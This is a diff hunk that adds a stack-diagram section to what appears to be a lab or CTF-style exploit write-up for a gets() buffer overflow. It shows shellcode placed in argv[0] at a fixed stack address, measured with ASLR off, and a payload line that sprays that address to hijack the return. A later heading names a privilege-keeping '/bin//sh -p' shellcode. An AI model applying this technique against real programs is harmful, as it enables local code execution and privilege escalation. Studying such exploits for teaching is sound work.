@@ -30,6 +30,26 @@
 SC_ADDR = 0x7fffffffefb9    # stack address of argv[0] (measured with ASLR off + env={})
 ```
 
+### Stack diagram — two regions in play
+
+The shellcode is **not** inside the overflowed buffer; it rides in `argv[0]` near
+the top of the stack. The `gets()` overflow only needs to spray its address.
+
+```
+ high addr ┌──────────────────────────────────┐
+           │ envp strings                       │
+           │ argv[0] = SHELLCODE  ──────────────┼─► sits at SC_ADDR (0x7fffffffefb9),
+           │ argv[] / envp[] pointers           │     near the top of the stack
+           │  …                                 │
+           ├──────────────────────────────────┤
+  rbp+0x08 │ return address           (8)       │ ◄─┐ leave;ret: `pop rbp` eats one SC_ADDR,
+  rbp+0x00 │ saved RBP               (8)       │ ◄─┤ `ret` jumps to the next → argv[0] shellcode
+           │ buf  (gets() target)              │ ◄─┘ overflow = p64(SC_ADDR)*8 + pivot byte
+ low addr  └──────────────────────────────────┘
+
+overflow = p64(SC_ADDR)*8 + b"\x78"    # 8× spray covers saved rbp/ret without a measured offset
+```
+
 ---
 
 ## 3. Shellcode — `execve("/bin//sh", ["/bin//sh","-p"], NULL)` (27B, NUL-free)
